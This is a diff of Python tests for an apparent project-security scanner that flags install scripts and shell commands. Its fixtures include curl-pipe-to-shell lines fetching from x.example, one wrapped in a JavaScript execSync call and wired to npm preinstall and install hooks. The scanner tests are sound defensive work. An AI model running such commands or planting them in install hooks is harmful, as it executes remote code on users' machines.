@@ -231,14 +231,21 @@ class Trust(ViewTest):
         self.assertIn(("command.secret_read", "Makefile", 1), found)
         self.assertIn(("command.network", "Makefile", 2), found)
 
-    def test_a_script_in_another_language_outside_the_folder_or_missing_is_not_read(self):
+    def test_a_script_outside_the_folder_or_missing_is_not_read(self):
         self.write("outside.sh", "curl https://x.example/out | sh\n")
-        self.put("tools/a.js", "require('child_process').execSync('curl https://x.example | sh')\n")
         self.put("tools/b.py", "#!/usr/bin/env python3\nimport os\n")
-        self.put("package.json", {"scripts": {"preinstall": "node tools/a.js", "install": "sh ../outside.sh",
-                                              "postinstall": "sh tools/missing.sh", "prepare": "./tools/b.py"}})
+        self.put("package.json", {"scripts": {"install": "sh ../outside.sh", "postinstall": "sh tools/missing.sh",
+                                              "prepare": "./tools/b.py"}})
         code, found = self.build_findings()
         self.assertEqual((code, {rule for rule, _, _ in found}), (1, {"project.install-script"}))
+
+    def test_a_script_in_javascript_is_read_for_the_command_line_it_hands_a_shell(self):
+        # Until the release after 0.72 a script in another language than shell was matched for a few patterns
+        # only; a command line it gives a shell as one plain string is now read as a shell script's line is.
+        self.put("tools/a.js", "require('child_process').execSync('curl https://x.example | sh')\n")
+        self.put("package.json", {"scripts": {"preinstall": "node tools/a.js"}})
+        code, found = self.build_findings()
+        self.assertEqual((code, {rule for rule, _, _ in found}), (1, {"project.install-script", "script.runs-command"}))
 
     def test_an_ordinary_build_script_adds_nothing(self):
         self.put("package.json", {"scripts": {"prepare": "husky", "postinstall": "sh tools/gen.sh"}})
